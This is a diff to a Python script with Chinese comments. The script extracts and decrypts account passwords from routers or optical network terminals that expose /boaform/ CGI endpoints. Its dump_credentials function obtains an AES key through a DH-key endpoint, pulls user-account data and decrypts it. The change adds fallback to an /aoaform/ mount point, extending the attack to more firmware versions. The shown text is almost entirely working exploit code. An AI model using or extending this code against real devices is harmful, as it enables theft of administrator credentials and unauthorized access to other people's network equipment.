@@ -121,6 +121,28 @@ def cgi_body(path):
     return {"mode_name": path, "nonedata": "%.17f" % random.random()}
 
 
+# 同一组 CGI 在不同固件版本上可能挂在 /boaform/ 或 /aoaform/ 下
+FORM_PREFIXES = ("/boaform/", "/aoaform/")
+
+
+def post_endpoint(cli, name, extra=None, prefixes=FORM_PREFIXES):
+    """依次尝试各挂载点，返回 (响应文本, 生效前缀)；全部失败抛最后一个异常。"""
+    last = None
+    for prefix in prefixes:
+        body = cgi_body(prefix + name)
+        if extra:
+            body.update(extra)
+        try:
+            return cli.post(prefix + name + ".cgi", body), prefix
+        except urllib.error.HTTPError as e:
+            log("WARN", "%s%s.cgi → HTTP %d（该固件无此挂载点）" % (prefix, name, e.code))
+            last = e
+        except Exception as e:
+            log("WARN", "%s%s.cgi → %s" % (prefix, name, e))
+            last = e
+    raise last
+
+
 def parse_result(text):
     m = re.search(r'["\']?result["\']?\s*:\s*["\']([^"\']+)["\']', text or "")
     return m.group(1) if m else None
@@ -130,16 +152,14 @@ def parse_result(text):
 # 核心: 读取并解密账号口令
 # --------------------------------------------------------------------------
 def dump_credentials(cli):
-    # 1) 同一会话协商 AES key
-    body = cgi_body("/boaform/web_gen_dh_key")
-    body["web_dh_pub"] = ""
-    raw = cli.post("/boaform/web_gen_dh_key.cgi", body)
+    # 1) 同一会话协商 AES key（boaform / aoaform 两种挂载点都试）
+    raw, prefix = post_endpoint(cli, "web_gen_dh_key", {"web_dh_pub": ""})
     key = json.loads(raw)["data"]["auc_private"].lower()
-    log("DH", "auc_private = %s" % key)
+    log("DH", "auc_private = %s（端点 %sweb_gen_dh_key.cgi）" % (key, prefix))
 
-    # 2) 同一会话拉账号信息
-    body = cgi_body("/boaform/web_query_user_show")
-    raw = cli.post("/boaform/web_query_user_show.cgi", body)
+    # 2) 同一会话拉账号信息，优先复用上一步生效的前缀
+    rest = tuple(p for p in FORM_PREFIXES if p != prefix)
+    raw, _ = post_endpoint(cli, "web_query_user_show", prefixes=(prefix,) + rest)
     data = json.loads(raw).get("data", {})
 
     # 3) 解密
